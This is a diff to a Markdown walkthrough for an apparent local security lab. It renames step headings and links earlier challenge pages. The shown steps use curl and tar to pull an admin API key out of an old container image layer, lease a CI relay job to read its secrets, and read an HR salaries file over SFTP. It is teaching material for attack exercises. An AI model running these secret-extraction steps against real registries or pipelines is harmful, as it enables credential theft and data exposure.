@@ -19,16 +19,14 @@ payroll on HR's SFTP server.
 <li>The password reads all of <code>private/salaries_2026.csv</code> over SFTP.</li>
 </ol>
 
-Challenge 3 already showed the file, but a preview stops at 20 rows, and the sign-off is in the
+[Behind the basePath](03-behind-the-basepath.md) already showed the file, but a preview stops at 20 rows, and the sign-off is in the
 last row. With the connection's own password you read the whole file.
 
 ## Steps
 
-### 1. The Admin key
+### Take the Admin key
 
-From challenge 8 (F11).
-
-Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md):
+Take the Admin key from the old `cell/api:1.8` image, as in [One Registry](08-one-registry.md) (F11):
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
@@ -38,13 +36,17 @@ OCI='Accept: application/vnd.oci.image.manifest.v1+json, application/vnd.docker.
 LAYER=$(curl -s -u "$AUTH" -H "$OCI" "$REGISTRY/v2/cell/api/manifests/1.8" | jq -r '.layers[3].digest')
 ADMIN=$(curl -s -u "$AUTH" "$REGISTRY/v2/cell/api/blobs/$LAYER" | tar -xzOf - app/seed/hoppa.env \
   | sed -n 's/^ADMIN_API_KEY=//p')
+echo "Admin key: ${ADMIN:0:6}..."
 ```
 
-### 2. The password of `hr-sftp`
+```text
+Admin key: pk_8d1...
+```
 
-From challenge 9 (F2). Reuse the agent you enrolled in challenge 9 and
-its pool. If you have not enrolled one yet, do the enrollment steps of
-[Tailored Spec](09-tailored-spec.md) first.
+### Get the password of `hr-sftp`
+
+This is [Tailored Spec](09-tailored-spec.md) (F2). Reuse the agent you enrolled there and
+its pool. If you have not enrolled one yet, do that page's enrollment steps first.
 
 ```bash
 POOL=$(docker compose run --rm agentctl whoami | jq -r .pool)
@@ -62,7 +64,7 @@ HTTP 200 POST /relay/v1/jobs/job_10f52cc1f58f/lease
 HTTP 200 GET /relay/v1/jobs/job_10f52cc1f58f/secrets
 ```
 
-### 3. The file
+### Read the file over SFTP
 
 HR's SFTP server is published on port 2222. The account is `hr`, as the connection
 says. `curl` speaks SFTP; `-k` skips the host key check, which is fine in the lab:
